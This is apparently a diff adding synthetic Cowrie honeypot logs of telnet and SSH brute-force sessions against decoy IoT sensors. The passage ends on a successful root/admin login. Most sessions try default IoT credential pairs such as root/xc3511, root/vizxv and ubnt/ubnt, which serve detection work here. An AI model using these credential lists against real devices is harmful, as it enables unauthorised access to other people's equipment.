+    "eventid": "cowrie.session.connect",
+    "timestamp": "2026-12-07T08:57:57+00:00",
+    "session": "hp-0062",
+    "src_ip": "10.0.42.206",
+    "dst_port": 2223,
+    "protocol": "telnet",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:57:57.350000+00:00",
+    "session": "hp-0062",
+    "src_ip": "10.0.42.206",
+    "username": "root",
+    "password": "juantech",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:57:57.700000+00:00",
+    "session": "hp-0062",
+    "src_ip": "10.0.42.206",
+    "username": "root",
+    "password": "123456",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:57:58.050000+00:00",
+    "session": "hp-0062",
+    "src_ip": "10.0.42.206",
+    "username": "root",
+    "password": "xc3511",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:57:58.400000+00:00",
+    "session": "hp-0062",
+    "src_ip": "10.0.42.206",
+    "username": "root",
+    "password": "vizxv",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:57:58.750000+00:00",
+    "session": "hp-0062",
+    "src_ip": "10.0.42.206",
+    "username": "root",
+    "password": "123456",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.session.closed",
+    "timestamp": "2026-12-07T08:57:59.190000+00:00",
+    "session": "hp-0062",
+    "src_ip": "10.0.42.206",
+    "duration": 3.03,
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.session.connect",
+    "timestamp": "2026-12-07T09:15:26+00:00",
+    "session": "hp-0063",
+    "src_ip": "10.0.42.111",
+    "dst_port": 2222,
+    "protocol": "ssh",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:15:26.350000+00:00",
+    "session": "hp-0063",
+    "src_ip": "10.0.42.111",
+    "username": "admin",
+    "password": "admin",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:15:26.700000+00:00",
+    "session": "hp-0063",
+    "src_ip": "10.0.42.111",
+    "username": "root",
+    "password": "123456",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:15:27.050000+00:00",
+    "session": "hp-0063",
+    "src_ip": "10.0.42.111",
+    "username": "root",
+    "password": "vizxv",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:15:27.400000+00:00",
+    "session": "hp-0063",
+    "src_ip": "10.0.42.111",
+    "username": "root",
+    "password": "juantech",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:15:27.750000+00:00",
+    "session": "hp-0063",
+    "src_ip": "10.0.42.111",
+    "username": "root",
+    "password": "123456",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.session.closed",
+    "timestamp": "2026-12-07T09:15:28.710000+00:00",
+    "session": "hp-0063",
+    "src_ip": "10.0.42.111",
+    "duration": 2.16,
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.session.connect",
+    "timestamp": "2026-12-07T08:31:30+00:00",
+    "session": "hp-0064",
+    "src_ip": "10.0.42.98",
+    "dst_port": 2223,
+    "protocol": "telnet",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:31:30.350000+00:00",
+    "session": "hp-0064",
+    "src_ip": "10.0.42.98",
+    "username": "root",
+    "password": "123456",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:31:30.700000+00:00",
+    "session": "hp-0064",
+    "src_ip": "10.0.42.98",
+    "username": "user",
+    "password": "12345",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:31:31.050000+00:00",
+    "session": "hp-0064",
+    "src_ip": "10.0.42.98",
+    "username": "ubnt",
+    "password": "ubnt",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.session.closed",
+    "timestamp": "2026-12-07T08:31:30.830000+00:00",
+    "session": "hp-0064",
+    "src_ip": "10.0.42.98",
+    "duration": 1.81,
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.session.connect",
+    "timestamp": "2026-12-07T09:32:48+00:00",
+    "session": "hp-0065",
+    "src_ip": "10.0.42.37",
+    "dst_port": 2223,
+    "protocol": "telnet",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:32:48.350000+00:00",
+    "session": "hp-0065",
+    "src_ip": "10.0.42.37",
+    "username": "root",
+    "password": "xc3511",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:32:48.700000+00:00",
+    "session": "hp-0065",
+    "src_ip": "10.0.42.37",
+    "username": "pi",
+    "password": "raspberry",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:32:49.050000+00:00",
+    "session": "hp-0065",
+    "src_ip": "10.0.42.37",
+    "username": "root",
+    "password": "xc3511",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:32:49.400000+00:00",
+    "session": "hp-0065",
+    "src_ip": "10.0.42.37",
+    "username": "user",
+    "password": "12345",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.session.closed",
+    "timestamp": "2026-12-07T09:32:51.120000+00:00",
+    "session": "hp-0065",
+    "src_ip": "10.0.42.37",
+    "duration": 1.45,
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.session.connect",
+    "timestamp": "2026-12-07T09:40:45+00:00",
+    "session": "hp-0066",
+    "src_ip": "10.0.42.208",
+    "dst_port": 2223,
+    "protocol": "telnet",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:40:45.350000+00:00",
+    "session": "hp-0066",
+    "src_ip": "10.0.42.208",
+    "username": "root",
+    "password": "juantech",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:40:45.700000+00:00",
+    "session": "hp-0066",
+    "src_ip": "10.0.42.208",
+    "username": "root",
+    "password": "vizxv",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:40:46.050000+00:00",
+    "session": "hp-0066",
+    "src_ip": "10.0.42.208",
+    "username": "ubnt",
+    "password": "ubnt",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:40:46.400000+00:00",
+    "session": "hp-0066",
+    "src_ip": "10.0.42.208",
+    "username": "admin",
+    "password": "admin",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.session.closed",
+    "timestamp": "2026-12-07T09:40:47.790000+00:00",
+    "session": "hp-0066",
+    "src_ip": "10.0.42.208",
+    "duration": 1.01,
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.session.connect",
+    "timestamp": "2026-12-07T09:30:12+00:00",
+    "session": "hp-0067",
+    "src_ip": "10.0.42.72",
+    "dst_port": 2223,
+    "protocol": "telnet",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:30:12.350000+00:00",
+    "session": "hp-0067",
+    "src_ip": "10.0.42.72",
+    "username": "pi",
+    "password": "raspberry",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:30:12.700000+00:00",
+    "session": "hp-0067",
+    "src_ip": "10.0.42.72",
+    "username": "ubnt",
+    "password": "ubnt",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:30:13.050000+00:00",
+    "session": "hp-0067",
+    "src_ip": "10.0.42.72",
+    "username": "root",
+    "password": "admin",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:30:13.400000+00:00",
+    "session": "hp-0067",
+    "src_ip": "10.0.42.72",
+    "username": "support",
+    "password": "support",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:30:13.750000+00:00",
+    "session": "hp-0067",
+    "src_ip": "10.0.42.72",
+    "username": "ubnt",
+    "password": "ubnt",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.session.closed",
+    "timestamp": "2026-12-07T09:30:13.240000+00:00",
+    "session": "hp-0067",
+    "src_ip": "10.0.42.72",
+    "duration": 1.31,
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.session.connect",
+    "timestamp": "2026-12-07T09:04:46+00:00",
+    "session": "hp-0068",
+    "src_ip": "10.0.42.97",
+    "dst_port": 2223,
+    "protocol": "telnet",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:04:46.350000+00:00",
+    "session": "hp-0068",
+    "src_ip": "10.0.42.97",
+    "username": "user",
+    "password": "12345",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:04:46.700000+00:00",
+    "session": "hp-0068",
+    "src_ip": "10.0.42.97",
+    "username": "root",
+    "password": "admin",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:04:47.050000+00:00",
+    "session": "hp-0068",
+    "src_ip": "10.0.42.97",
+    "username": "user",
+    "password": "12345",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.session.closed",
+    "timestamp": "2026-12-07T09:04:49.080000+00:00",
+    "session": "hp-0068",
+    "src_ip": "10.0.42.97",
+    "duration": 1.01,
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.session.connect",
+    "timestamp": "2026-12-07T09:27:16+00:00",
+    "session": "hp-0069",
+    "src_ip": "10.0.42.135",
+    "dst_port": 2222,
+    "protocol": "ssh",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:27:16.350000+00:00",
+    "session": "hp-0069",
+    "src_ip": "10.0.42.135",
+    "username": "support",
+    "password": "support",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:27:16.700000+00:00",
+    "session": "hp-0069",
+    "src_ip": "10.0.42.135",
+    "username": "support",
+    "password": "support",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:27:17.050000+00:00",
+    "session": "hp-0069",
+    "src_ip": "10.0.42.135",
+    "username": "root",
+    "password": "admin",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:27:17.400000+00:00",
+    "session": "hp-0069",
+    "src_ip": "10.0.42.135",
+    "username": "root",
+    "password": "123456",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.session.closed",
+    "timestamp": "2026-12-07T09:27:17.510000+00:00",
+    "session": "hp-0069",
+    "src_ip": "10.0.42.135",
+    "duration": 1.77,
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.session.connect",
+    "timestamp": "2026-12-07T09:04:24+00:00",
+    "session": "hp-0070",
+    "src_ip": "10.0.42.88",
+    "dst_port": 2223,
+    "protocol": "telnet",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:04:24.350000+00:00",
+    "session": "hp-0070",
+    "src_ip": "10.0.42.88",
+    "username": "user",
+    "password": "12345",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:04:24.700000+00:00",
+    "session": "hp-0070",
+    "src_ip": "10.0.42.88",
+    "username": "ubnt",
+    "password": "ubnt",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:04:25.050000+00:00",
+    "session": "hp-0070",
+    "src_ip": "10.0.42.88",
+    "username": "pi",
+    "password": "raspberry",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:04:25.400000+00:00",
+    "session": "hp-0070",
+    "src_ip": "10.0.42.88",
+    "username": "user",
+    "password": "12345",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:04:25.750000+00:00",
+    "session": "hp-0070",
+    "src_ip": "10.0.42.88",
+    "username": "ubnt",
+    "password": "ubnt",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.session.closed",
+    "timestamp": "2026-12-07T09:04:25.640000+00:00",
+    "session": "hp-0070",
+    "src_ip": "10.0.42.88",
+    "duration": 1.89,
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.session.connect",
+    "timestamp": "2026-12-07T09:14:40+00:00",
+    "session": "hp-0071",
+    "src_ip": "10.0.42.74",
+    "dst_port": 2222,
+    "protocol": "ssh",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:14:40.350000+00:00",
+    "session": "hp-0071",
+    "src_ip": "10.0.42.74",
+    "username": "ubnt",
+    "password": "ubnt",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:14:40.700000+00:00",
+    "session": "hp-0071",
+    "src_ip": "10.0.42.74",
+    "username": "root",
+    "password": "123456",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.session.closed",
+    "timestamp": "2026-12-07T09:14:42.580000+00:00",
+    "session": "hp-0071",
+    "src_ip": "10.0.42.74",
+    "duration": 3.08,
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.session.connect",
+    "timestamp": "2026-12-07T08:56:48+00:00",
+    "session": "hp-0072",
+    "src_ip": "10.0.42.59",
+    "dst_port": 2222,
+    "protocol": "ssh",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:56:48.350000+00:00",
+    "session": "hp-0072",
+    "src_ip": "10.0.42.59",
+    "username": "root",
+    "password": "vizxv",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:56:48.700000+00:00",
+    "session": "hp-0072",
+    "src_ip": "10.0.42.59",
+    "username": "root",
+    "password": "juantech",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:56:49.050000+00:00",
+    "session": "hp-0072",
+    "src_ip": "10.0.42.59",
+    "username": "user",
+    "password": "12345",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:56:49.400000+00:00",
+    "session": "hp-0072",
+    "src_ip": "10.0.42.59",
+    "username": "root",
+    "password": "juantech",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.session.closed",
+    "timestamp": "2026-12-07T08:56:49.480000+00:00",
+    "session": "hp-0072",
+    "src_ip": "10.0.42.59",
+    "duration": 1.04,
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.session.connect",
+    "timestamp": "2026-12-07T08:58:48+00:00",
+    "session": "hp-0073",
+    "src_ip": "10.0.42.85",
+    "dst_port": 2222,
+    "protocol": "ssh",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:58:48.350000+00:00",
+    "session": "hp-0073",
+    "src_ip": "10.0.42.85",
+    "username": "root",
+    "password": "vizxv",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:58:48.700000+00:00",
+    "session": "hp-0073",
+    "src_ip": "10.0.42.85",
+    "username": "root",
+    "password": "admin",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.session.closed",
+    "timestamp": "2026-12-07T08:58:50.500000+00:00",
+    "session": "hp-0073",
+    "src_ip": "10.0.42.85",
+    "duration": 1.1,
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.session.connect",
+    "timestamp": "2026-12-07T08:36:30+00:00",
+    "session": "hp-0074",
+    "src_ip": "10.0.42.23",
+    "dst_port": 2223,
+    "protocol": "telnet",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:36:30.350000+00:00",
+    "session": "hp-0074",
+    "src_ip": "10.0.42.23",
+    "username": "support",
+    "password": "support",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:36:30.700000+00:00",
+    "session": "hp-0074",
+    "src_ip": "10.0.42.23",
+    "username": "root",
+    "password": "123456",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.session.closed",
+    "timestamp": "2026-12-07T08:36:32.890000+00:00",
+    "session": "hp-0074",
+    "src_ip": "10.0.42.23",
+    "duration": 2.18,
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.session.connect",
+    "timestamp": "2026-12-07T09:44:50+00:00",
+    "session": "hp-0075",
+    "src_ip": "10.0.42.132",
+    "dst_port": 2223,
+    "protocol": "telnet",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:44:50.350000+00:00",
+    "session": "hp-0075",
+    "src_ip": "10.0.42.132",
+    "username": "root",
+    "password": "admin",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:44:50.700000+00:00",
+    "session": "hp-0075",
+    "src_ip": "10.0.42.132",
+    "username": "root",
+    "password": "vizxv",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.session.closed",
+    "timestamp": "2026-12-07T09:44:53.060000+00:00",
+    "session": "hp-0075",
+    "src_ip": "10.0.42.132",
+    "duration": 1.95,
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.session.connect",
+    "timestamp": "2026-12-07T08:41:15+00:00",
+    "session": "hp-0076",
+    "src_ip": "10.0.42.112",
+    "dst_port": 2223,
+    "protocol": "telnet",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:41:15.350000+00:00",
+    "session": "hp-0076",
+    "src_ip": "10.0.42.112",
+    "username": "root",
+    "password": "admin",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:41:15.700000+00:00",
+    "session": "hp-0076",
+    "src_ip": "10.0.42.112",
+    "username": "root",
+    "password": "xc3511",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:41:16.050000+00:00",
+    "session": "hp-0076",
+    "src_ip": "10.0.42.112",
+    "username": "root",
+    "password": "xc3511",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:41:16.400000+00:00",
+    "session": "hp-0076",
+    "src_ip": "10.0.42.112",
+    "username": "root",
+    "password": "juantech",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:41:16.750000+00:00",
+    "session": "hp-0076",
+    "src_ip": "10.0.42.112",
+    "username": "root",
+    "password": "vizxv",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.session.closed",
+    "timestamp": "2026-12-07T08:41:16+00:00",
+    "session": "hp-0076",
+    "src_ip": "10.0.42.112",
+    "duration": 1.4,
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.session.connect",
+    "timestamp": "2026-12-07T09:38:48+00:00",
+    "session": "hp-0077",
+    "src_ip": "10.0.42.165",
+    "dst_port": 2222,
+    "protocol": "ssh",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:38:48.350000+00:00",
+    "session": "hp-0077",
+    "src_ip": "10.0.42.165",
+    "username": "support",
+    "password": "support",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:38:48.700000+00:00",
+    "session": "hp-0077",
+    "src_ip": "10.0.42.165",
+    "username": "support",
+    "password": "support",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:38:49.050000+00:00",
+    "session": "hp-0077",
+    "src_ip": "10.0.42.165",
+    "username": "root",
+    "password": "vizxv",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:38:49.400000+00:00",
+    "session": "hp-0077",
+    "src_ip": "10.0.42.165",
+    "username": "root",
+    "password": "juantech",
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.session.closed",
+    "timestamp": "2026-12-07T09:38:51.180000+00:00",
+    "session": "hp-0077",
+    "src_ip": "10.0.42.165",
+    "duration": 1.53,
+    "sensor": "iot-nvr-decoy-03"
+  },
+  {
+    "eventid": "cowrie.session.connect",
+    "timestamp": "2026-12-07T08:41:04+00:00",
+    "session": "hp-0078",
+    "src_ip": "10.0.42.166",
+    "dst_port": 2222,
+    "protocol": "ssh",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:41:04.350000+00:00",
+    "session": "hp-0078",
+    "src_ip": "10.0.42.166",
+    "username": "root",
+    "password": "vizxv",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:41:04.700000+00:00",
+    "session": "hp-0078",
+    "src_ip": "10.0.42.166",
+    "username": "root",
+    "password": "123456",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.session.closed",
+    "timestamp": "2026-12-07T08:41:05.180000+00:00",
+    "session": "hp-0078",
+    "src_ip": "10.0.42.166",
+    "duration": 1.22,
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.session.connect",
+    "timestamp": "2026-12-07T08:44:12+00:00",
+    "session": "hp-0079",
+    "src_ip": "10.0.42.50",
+    "dst_port": 2222,
+    "protocol": "ssh",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:44:12.350000+00:00",
+    "session": "hp-0079",
+    "src_ip": "10.0.42.50",
+    "username": "root",
+    "password": "juantech",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:44:12.700000+00:00",
+    "session": "hp-0079",
+    "src_ip": "10.0.42.50",
+    "username": "support",
+    "password": "support",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:44:13.050000+00:00",
+    "session": "hp-0079",
+    "src_ip": "10.0.42.50",
+    "username": "root",
+    "password": "vizxv",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:44:13.400000+00:00",
+    "session": "hp-0079",
+    "src_ip": "10.0.42.50",
+    "username": "root",
+    "password": "admin",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.session.closed",
+    "timestamp": "2026-12-07T08:44:13.360000+00:00",
+    "session": "hp-0079",
+    "src_ip": "10.0.42.50",
+    "duration": 2.5,
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.session.connect",
+    "timestamp": "2026-12-07T09:49:17+00:00",
+    "session": "hp-0080",
+    "src_ip": "10.0.42.28",
+    "dst_port": 2222,
+    "protocol": "ssh",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:49:17.350000+00:00",
+    "session": "hp-0080",
+    "src_ip": "10.0.42.28",
+    "username": "admin",
+    "password": "admin",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:49:17.700000+00:00",
+    "session": "hp-0080",
+    "src_ip": "10.0.42.28",
+    "username": "pi",
+    "password": "raspberry",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:49:18.050000+00:00",
+    "session": "hp-0080",
+    "src_ip": "10.0.42.28",
+    "username": "root",
+    "password": "123456",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:49:18.400000+00:00",
+    "session": "hp-0080",
+    "src_ip": "10.0.42.28",
+    "username": "user",
+    "password": "12345",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:49:18.750000+00:00",
+    "session": "hp-0080",
+    "src_ip": "10.0.42.28",
+    "username": "admin",
+    "password": "admin",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.session.closed",
+    "timestamp": "2026-12-07T09:49:19.350000+00:00",
+    "session": "hp-0080",
+    "src_ip": "10.0.42.28",
+    "duration": 2.98,
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.session.connect",
+    "timestamp": "2026-12-07T08:57:20+00:00",
+    "session": "hp-0081",
+    "src_ip": "10.0.42.28",
+    "dst_port": 2222,
+    "protocol": "ssh",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:57:20.350000+00:00",
+    "session": "hp-0081",
+    "src_ip": "10.0.42.28",
+    "username": "root",
+    "password": "juantech",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:57:20.700000+00:00",
+    "session": "hp-0081",
+    "src_ip": "10.0.42.28",
+    "username": "root",
+    "password": "juantech",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T08:57:21.050000+00:00",
+    "session": "hp-0081",
+    "src_ip": "10.0.42.28",
+    "username": "root",
+    "password": "vizxv",
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.session.closed",
+    "timestamp": "2026-12-07T08:57:21.850000+00:00",
+    "session": "hp-0081",
+    "src_ip": "10.0.42.28",
+    "duration": 1.92,
+    "sensor": "iot-cam-decoy-01"
+  },
+  {
+    "eventid": "cowrie.session.connect",
+    "timestamp": "2026-12-07T09:25:03+00:00",
+    "session": "hp-0082",
+    "src_ip": "192.168.56.189",
+    "dst_port": 2223,
+    "protocol": "telnet",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:25:04+00:00",
+    "session": "hp-0082",
+    "src_ip": "192.168.56.189",
+    "username": "support",
+    "password": "support",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.failed",
+    "timestamp": "2026-12-07T09:25:05+00:00",
+    "session": "hp-0082",
+    "src_ip": "192.168.56.189",
+    "username": "root",
+    "password": "123456",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
+    "eventid": "cowrie.login.success",
+    "timestamp": "2026-12-07T09:25:06+00:00",
+    "session": "hp-0082",
+    "src_ip": "192.168.56.189",
+    "username": "root",
+    "password": "admin",
+    "sensor": "iot-router-decoy-02"
+  },
+  {
